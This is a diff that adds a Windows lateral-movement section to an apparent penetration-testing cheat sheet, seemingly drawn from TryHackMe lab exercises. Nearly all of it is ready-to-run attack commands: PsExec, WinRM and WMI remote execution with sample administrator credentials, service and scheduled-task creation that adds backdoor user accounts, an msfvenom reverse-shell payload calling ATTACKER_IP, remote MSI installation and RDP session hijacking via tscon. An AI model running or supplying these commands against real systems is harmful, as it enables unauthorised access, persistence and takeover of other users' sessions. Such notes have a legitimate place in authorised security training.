@@ -234,7 +234,103 @@ The files for windows are also located in the same place.
 Refer to [wesng](https://github.com/bitsadmin/wesng)
 
 # Installation
+## Windows 
+#### Process Creation
+```pwsh
+#PSEXEC
+#Port: TCP445
+psexec64.exe \\MACHINE_IP -u Administrator -p Mypass123 -i cmd.exe
 
+#WinRM
+# Port: TCP5985 / TCP5986(WinRM HTTPS)
+#CMD:
+winrs.exe -u:Administrator -p:Mypass123 -r:target cmd
+
+#PowerShell:
+$username = 'Administrator';
+$password = 'Mypass123';
+$securePassword = ConvertTo-SecureString $password -AsPlainText -Force; 
+$credential = New-Object System.Management.Automation.PSCredential $username, $securePassword;
+Enter-PSSession -Computername TARGET -Credential $credential
+Invoke-Command -Computername TARGET -Credential $credential -ScriptBlock {whoami}
+
+
+#sc
+#Port: TCP135, TCP445, TCP139
+sc.exe \\TARGET create THMservice binPath= "net user munra Pass123 /add" start= auto
+sc.exe \\TARGET start THMservice
+sc.exe \\TARGET stop THMservice
+sc.exe \\TARGET delete THMservice
+## EXE-Service Files with msfvenom
+msfvenom -p windows/shell/reverse_tcp -f exe-service LHOST=ATTACKER_IP LPORT=4444 -o myservice.exe
+
+
+#Scheduled Tasks
+schtasks /s TARGET /RU "SYSTEM" /create /tn "THMtask1" /tr "<command/payload to execute>" /sc ONCE /sd 01/01/1970 /st 00:00 
+
+schtasks /s TARGET /run /TN "THMtask1" 
+schtasks /S TARGET /TN "THMtask1" /DELETE /F
+
+```
+#### Process Creation with WMI
+```pwsh
+# PowerShell
+$username = 'Administrator';
+$password = 'Mypass123';
+$securePassword = ConvertTo-SecureString $password -AsPlainText -Force;
+$credential = New-Object System.Management.Automation.PSCredential $username, $securePassword;
+$Opt = New-CimSessionOption -Protocol DCOM
+$Session = New-Cimsession -ComputerName TARGET -Credential $credential -SessionOption $Opt -ErrorAction Stop
+
+# Remote Process Creation using WMI
+$Command = "powershell.exe -Command Set-Content -Path C:\text.txt -Value munrawashere";
+
+Invoke-CimMethod -CimSession $Session -ClassName Win32_Process -MethodName Create -Arguments @{
+CommandLine = $Command
+}
+wmic.exe /user:Administrator /password:Mypass123 /node:TARGET process call create "cmd.exe /c calc.exe" 
+
+
+# Remote Service Creation
+Invoke-CimMethod -CimSession $Session -ClassName Win32_Service -MethodName Create -Arguments @{
+Name = "THMService2";
+DisplayName = "THMService2";
+PathName = "net user munra2 Pass123 /add"; # Your payload
+ServiceType = [byte]::Parse("16"); # Win32OwnProcess : Start service in a new process
+StartMode = "Manual"
+}
+$Service = Get-CimInstance -CimSession $Session -ClassName Win32_Service -filter "Name LIKE 'THMService2'"
+Invoke-CimMethod -InputObject $Service -MethodName StartService
+Invoke-CimMethod -InputObject $Service -MethodName StopService
+Invoke-CimMethod -InputObject $Service -MethodName Delete
+
+# Create Scheduled Task Remotely
+# Payload must be split in Command and Args
+$Command = "cmd.exe"
+$Args = "/c net user munra22 aSdf1234 /add"
+
+$Action = New-ScheduledTaskAction -CimSession $Session -Execute $Command -Argument $Args
+Register-ScheduledTask -CimSession $Session -Action $Action -User "NT AUTHORITY\SYSTEM" -TaskName "THMtask2"
+Start-ScheduledTask -CimSession $Session -TaskName "THMtask2"
+
+Unregister-ScheduledTask -CimSession $Session -TaskName "THMtask2"
+
+# Install MSI Packages through WMI
+Invoke-CimMethod -CimSession $Session -ClassName Win32_Product -MethodName Install -Arguments @{PackageLocation = "C:\Windows\myinstaller.msi"; Options = ""; AllUsers = $false}
+
+wmic /node:TARGET /user:DOMAIN\USER product call install PackageLocation=c:\Windows\myinstaller.msi
+
+```
+
+#### Hijack RDP Sessions
+```pwsh
+# get system
+PsExec64.exe -s cmd.exe
+#show all open sessions
+query user
+# connect to session
+tscon 3 /dest:rdp-tcp#6
+```
 
 # Command & Control
 ## Metasploit
